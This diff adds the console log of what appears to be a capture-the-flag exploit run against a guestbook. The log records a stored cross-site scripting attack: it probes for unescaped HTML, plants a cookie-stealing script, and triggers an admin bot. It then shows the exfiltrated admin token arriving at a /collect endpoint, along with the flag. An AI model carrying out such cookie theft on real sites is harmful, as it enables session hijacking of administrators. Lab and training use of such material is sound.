@@ -1,0 +1,7 @@
+[*] Probe: store harmless HTML and see if it renders as markup
+    stored: <ul><li><b>zq1</b></li></ul>
+[*] <b> came back unescaped -> store a script that sends the cookie out
+[*] Trigger the admin bot to view the guestbook
+    bot: {'bot': 'visited'}
+    exfil: {'args': {'c': 'admin_token=FLAG{stored_payload_waits_for_admin}'}, 'body': '', 'path': '/collect?c=admin_token%3DFLAG%7Bstored_payload_waits_for_admin%7D'}
+[+] FLAG: FLAG{stored_payload_waits_for_admin}
